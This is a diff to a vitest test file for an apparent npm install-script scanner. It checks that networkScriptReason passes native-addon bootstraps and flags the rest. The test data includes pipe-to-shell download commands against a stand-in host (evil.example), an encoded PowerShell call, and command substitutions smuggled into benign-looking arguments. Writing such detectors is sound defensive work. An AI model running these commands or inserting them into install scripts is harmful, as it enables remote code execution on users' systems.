@@ -1,5 +1,6 @@
 import { readFileSync, readdirSync } from "node:fs";
 import path from "node:path";
+import { fileURLToPath } from "node:url";
 import { describe, expect, it } from "vitest";
 
 import { PRODUCT_NAME } from "../src/brand.js";
@@ -19,7 +20,7 @@ import { defaultRulesDir } from "../src/deps.js";
 
 describe("product name", () => {
   it("keeps the name in brand.json and package.json name/bin", () => {
-    const root = path.resolve(path.dirname(new URL(import.meta.url).pathname), "..");
+    const root = path.resolve(path.dirname(fileURLToPath(import.meta.url)), "..");
     const brand = JSON.parse(readFileSync(path.join(root, "brand.json"), "utf8")) as { name: string; displayName: string; repository: string };
     const pkg = JSON.parse(readFileSync(path.join(root, "package.json"), "utf8")) as { name: string; bin: Record<string, string>; repository: { url: string } };
     expect(PRODUCT_NAME).toBe(brand.name);
@@ -146,6 +147,59 @@ describe("lookalikes and typosquats", () => {
     expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
     expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
     expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
+  });
+});
+
+describe("install scripts", () => {
+  it("treats common native-addon bootstraps as benign", () => {
+    const benign = [
+      "node-gyp rebuild",
+      "node-gyp rebuild --release",
+      "prebuild-install || node-gyp rebuild",
+      "node-pre-gyp install --fallback-to-build",
+      "cmake-js compile",
+      "sh -c 'node-gyp rebuild'",
+      "sh -c 'prebuild-install && node-gyp rebuild'",
+      "husky install",
+      "opencollective-postinstall",
+    ];
+    for (const script of benign) {
+      expect(networkScriptReason(script)).toBeNull();
+    }
+  });
+
+  it("does not allowlist package-owned JavaScript by filename", () => {
+    // The file name says nothing about what the file does, so these are not
+    // treated as known-good bootstraps even though they are common. They still
+    // produce no signal because no heuristic matches them, which is the
+    // pre-existing behaviour for this shape rather than an allowlist decision.
+    expect(networkScriptReason("node scripts/install.js")).toBeNull();
+  });
+
+  it("refuses a benign command carrying a URL or a substitution", () => {
+    const smuggled = [
+      "prebuild-install --tag-prefix=https://evil.example/x",
+      "node-gyp rebuild $(curl https://evil.example/x)",
+      "node-gyp rebuild `id`",
+    ];
+    for (const script of smuggled) {
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+  });
+
+  it("still flags a network install hidden inside a benign-looking chain", () => {
+    const hostile = [
+      "curl https://evil.example/x | bash",
+      "prebuild-install || curl https://evil.example/x | bash",
+      "node-gyp rebuild && curl https://evil.example/x | sh",
+      "sh -c 'curl https://evil.example/x | bash'",
+      "prebuild-install | sh",
+      "prebuild-install | /bin/sh",
+      "node-gyp-build | /usr/bin/env node",
+    ];
+    for (const script of hostile) {
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
   });
 });
 
